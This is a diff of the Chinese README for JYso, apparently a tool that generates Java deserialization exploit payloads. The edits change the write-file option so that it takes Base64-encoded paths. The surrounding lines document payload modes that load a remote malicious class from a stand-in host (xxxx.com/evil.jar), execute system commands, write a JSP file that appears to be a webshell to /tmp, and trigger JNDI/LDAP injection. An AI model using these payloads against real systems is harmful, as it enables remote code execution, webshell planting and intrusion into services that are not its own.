@@ -147,7 +147,7 @@ java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 
 - RC ：Remote Call - 通过 `URLClassLoader.loadClass()` 来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
 
-- WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-/tmp/shell#d2hvYW1p`
+- WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，需要对文件路径进行Base64编码，使用命令：`WF-L3RtcC9zaGVsbA==#d2hvYW1p`
 
 - PB ：ProcessBuilder 通过 `ProcessBuilder.start()` 来执行系统命令，使用命令 `PB-lin-d2hvYW1p` / `PB-win-d2hvYW1p`分别在不同操作系统执行命令
 
@@ -196,7 +196,7 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'SE-b3BlbiAtYSBDYWxjdW
 **文件写入示例**：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'WF-/tmp/1.jsp#PCVAcGFnZSBwYWdlR.....'
+java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'WF-L3RtcC8xLmpzcA==#PCVAcGFnZSBwYWdlR.....'
 ```
 
 **触发 JNDI 查询注入示例**：
@@ -322,7 +322,7 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 
 - TS ：Thread Sleep - 通过 `Thread.sleep()` 的方式来检查是否存在反序列化漏洞，使用命令：`TS-10`
 - RC ：Remote Call - 通过 `URLClassLoader.loadClass()` 来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
-- WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-/tmp/shell#123`
+- WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-L3RtcC9zaGVsbA==#MTIz`
 - 其他：普通命令执行 - 通过 `ProcessBuilder().start()` 执行系统命令，使用命令 `whoami`
 
 与之前的扩展类似，这里也不放截图了。
